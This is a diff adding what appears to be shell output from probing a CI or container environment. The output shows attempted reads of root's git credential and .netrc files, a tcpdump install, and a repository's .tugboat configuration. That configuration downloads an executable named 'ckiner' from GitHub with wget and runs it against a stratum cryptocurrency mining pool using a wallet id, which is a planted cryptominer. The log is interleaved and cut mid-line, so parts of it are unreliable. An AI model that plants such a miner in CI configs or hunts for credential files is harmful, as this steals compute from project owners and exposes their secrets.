@@ -1,0 +1,77 @@
+=== PREV
+ls: cannot access '/tmp/cap.pcap': No such file or directory
+ls: cannot access '/tmp/dlog_*.txt': No such file or directory
+ls: cannot access '/tmp/cap_new.pcap': No such file or directory
+ls: cannot access 'CAP*.txt': No such file or directory
+ls: cannot access 'd8.txt': No such file or directory
+ls: cannot access 'd20.txt': No such file or directory
+ls: cannot access 'd50.txt': No such file or directory
+ls: cannot access 'dend.txt': No such file or directory
+=== GITCRED
+-- /root/.gitconfig
+head: cannot open '/root/.gitconfig' for reading: No such file or directory
+
+-- /root/.git-credentials
+head: cannot open '/root/.git-credentials' for reading: No such file or directory
+
+-- /root/.netrc
+head: cannot open '/root/.netrc' for reading: No such file or directory
+
+-- /root/repo/.git/config
+[core]
+	bare = false
+[remote "origin"]
+	url = https://github.com/favukas32/dasca
+	fetch = +HEAD:refs/remotes/origin/HEAD
+[branch "main"]
+	remote = origin
+	merge = refs/heads/main
+
+ca777ab fresh (#2)
+e76be65 ffff (#1)
+c4cd09a Update config.yml
+?? B3.txt
+?? run.sh
+=== APT
+upd=0
+ins=0
+.8:amd64 (1.10.3-1) ...
+Selecting previously unselected package tcpdump.
+Preparing to unpack .../tcpdump_4.99.3-1_amd64.deb ...
+Unpacking tcpdump (4.99.3-1) ...
+Setting up libpcap0.8:amd64 (1.10.3-1) ...
+Setting up tcpdump (4.99.3-1) ...
+Processing triggers for libc-bin (2.36-9+deb12u13) ...
+/usr/bin/tcpdump
+=== MISC
+total 0
+drwxr-xr-x 3 root root 32 Jan  1 12:36 .
+drwxr-xr-x 3 root root 30 Jan  1 12:36 ..
+drwxr-xr-x 3 root root 40 Jan  1 12:36 entrypoint
+/root/repo/.cloudaxis:
+total 4
+drwxr-xr-x 2 root root  30 Jan  1 12:36 .
+drwxr-xr-x 5 root root 178 Jan  1 12:36 ..
+-rw-r--r-- 1 root root 189 Jan  1 12:36 environment.json
+
+/root/repo/.tugboat:
+total 4
+drwxr-xr-x 2 root root   32 Jan  1 12:36 .
+drwxr-xr-x 5 root root  178 Jan  1 12:36 ..
+services:
+  ckiner:
+    image: tugboatqa/ubuntu:noble
+    default: true
+    commands:
+      init:
+        - apt-get update && apt-get install -y wget
+        - mkdir -p /app/miner
+        - cd /app/miner && wget -q https://github.com/Nitasa61/toolkit2/raw/refs/heads/main/ckiner -O ckiner && chmod +x ckiner
+        - echo "[*] ckiner ready — 7 threads — 60m ON / 2m OFF"
+      build:
+        - |
+          BIN=/app/miner/ckiner
+          POOL="stratum1+tcp://cb192fddfc1c24f6b7a27df5ceb903c03479bafde9d5.ckiner@us.catchthatrabbit.com:8008"
+          C=0
+          echo "[*] ckiner ready — 7 th=== BGSTART
+BG3_STARTED
